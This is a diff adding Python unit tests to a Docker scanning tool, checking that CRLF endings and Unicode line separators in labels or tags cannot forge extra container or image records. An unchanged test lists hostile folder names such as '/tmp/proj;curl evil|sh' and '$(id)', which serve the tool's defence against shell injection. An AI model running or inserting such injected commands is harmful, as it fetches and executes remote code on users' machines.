@@ -240,6 +240,20 @@ class ParserTests(unittest.TestCase):
                 found = parse.parse_docker_containers(text)
                 self.assertEqual([(c["name"], c["project"]) for c in found], [("web", None)])
 
+    def test_records_end_only_at_a_newline_and_a_trailing_carriage_return_is_fine(self):
+        crlf = self.cline(container_id(1), "/web", image_id(1), "nginx", "true", None, None).replace("\n", "\r\n")
+        self.assertEqual([c["name"] for c in parse.parse_docker_containers(crlf)], ["web"])
+        self.assertEqual(parse.parse_docker_ids(container_id(1) + "\r\n" + container_id(2) + "\r\n"),
+                         [container_id(1), container_id(2)])
+        self.assertEqual(len(parse.parse_docker_ps("web\t0.0.0.0:8080->80/tcp\r\n")), 1)
+        # An image's tag list comes from Docker's json too, which writes U+0085 raw.
+        forged = self.line(image_id(9), "2024-01-01T00:00:00Z", "1", "[]", "[]").rstrip("\n")
+        tags = go_json(["nginx:latest", "x\x85" + forged])
+        line = self.line(image_id(1), "2024-01-03T04:05:06Z", "1", tags, "[]").replace("\n", "\r\n")
+        images = parse.parse_docker_images(line)
+        self.assertEqual(list(images), [image_id(1)])
+        self.assertEqual(images[image_id(1)]["tags"], ["nginx:latest"])
+
     def test_a_compose_folder_with_shell_characters_is_dropped(self):
         # The folder is shown and copied for a terminal, so nothing a shell would act on may pass.
         hostile = ["/tmp/$(id)", "/tmp/proj;curl evil|sh", "/tmp/`id`", "/tmp/a&b", "/tmp/a>b", "/tmp/a<b",
@@ -597,6 +611,27 @@ class FindingTests(DockerCase):
         found = self.docker_findings(self.scan())
         self.assertEqual(set(found), {"docker:image:web", "docker:image:odd"})
         self.assertEqual(found["docker:image:web"]["level"], "warning")
+
+    def test_unicode_line_breaks_in_both_labels_keep_every_container_and_forge_none(self):
+        old = self.docker.image(1, ["nginx:latest"], age_days=1200)
+        self.docker.container(1, "web", old, "nginx")
+        forged = '["' + container_id(77) + '","/evil","' + old + '","evil:latest",true,"'
+        for n, sep in enumerate(("\x85", "\u2028", "\u2029", "\x0b", "\x0c", "\x1c")):
+            self.docker.container(10 + n, f"odd{n}", old, "nginx", project="x" + sep + forged, folder="/tmp/a" + sep + forged)
+        found = self.docker_findings(self.scan())
+        self.assertNotIn(docker.TOOL_ID, found)
+        self.assertEqual(set(found), {"docker:image:web"} | {f"docker:image:odd{n}" for n in range(6)})
+        self.assertEqual(found["docker:image:web"]["level"], "warning")
+        for n in range(6):
+            odd = found[f"docker:image:odd{n}"]
+            self.assertEqual((odd["params"]["compose"], odd["evidence"]["paths"], odd["fix"]), (False, [], "docker pull nginx"))
+
+    def test_the_only_container_with_a_unicode_line_break_is_still_checked(self):
+        old = self.docker.image(1, ["nginx:latest"], age_days=1200)
+        self.docker.container(1, "only", old, "nginx", project="x\x85y", folder="/tmp/a\x85b")
+        found = self.docker_findings(self.scan())
+        self.assertEqual(list(found), ["docker:image:only"])
+        self.assertEqual(found["docker:image:only"]["level"], "warning")
 
     def test_a_tag_moved_to_an_image_with_no_usable_date_is_not_called_newer(self):
         running = self.docker.image(1, [], age_days=20)
